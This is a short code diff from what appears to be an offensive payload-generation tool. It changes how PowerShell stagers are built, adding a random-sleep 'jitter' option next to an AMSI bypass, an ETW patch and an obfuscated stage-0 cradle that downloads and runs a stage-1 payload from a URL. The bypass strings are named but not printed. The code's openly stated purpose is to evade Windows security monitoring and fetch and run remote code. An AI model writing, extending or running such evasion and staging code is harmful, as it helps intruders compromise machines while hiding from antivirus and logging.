@@ -281,13 +281,15 @@ def _obfuscate_ps1(text):
 def _evasion_header():
     """Return the evasion pre-execution header (never obfuscated)."""
     f = state._payload_flags
-    if not f['amsi'] and not f['etw']:
+    sf = state._staging_flags
+    if not f['amsi'] and not f['etw'] and not sf['jitter']:
         return ''
     parts = []
-    if f['etw']:
+    if sf['jitter']:
         parts.append('Start-Sleep -Seconds (Get-Random -Minimum 30 -Maximum 120)')
-    parts.append(_AMSI_BYPASS.rstrip('\n'))
-    parts.append('[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12')
+    if f['amsi'] or f['etw']:
+        parts.append(_AMSI_BYPASS.rstrip('\n'))
+        parts.append('[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12')
     if f['etw']:
         parts.append(_ETW_PATCH.rstrip('\n'))
     if f['amsi'] or f['etw']:
@@ -625,10 +627,11 @@ def _generate_stage0(stage1_url):
     )
     if pf['amsi']:
         parts.append(_AMSI_BYPASS.rstrip('\n'))
-    if pf['etw']:
+    if sf['jitter']:
         parts.append(
             'Start-Sleep -Seconds (Get-Random -Minimum 30 -Maximum 120)'
         )
+    if pf['etw']:
         parts.append(_ETW_PATCH.rstrip('\n'))
     download = _obfuscate_cradle_download(stage1_url)
     execute = _obfuscate_cradle_execute(download)
@@ -720,6 +723,7 @@ def _apply_cradle_evasion():
         state._payload_flags['amsi']
         or state._payload_flags['etw']
         or state._staging_flags['cradle']
+        or state._staging_flags['jitter']
     )
 
     if needs_stage0:
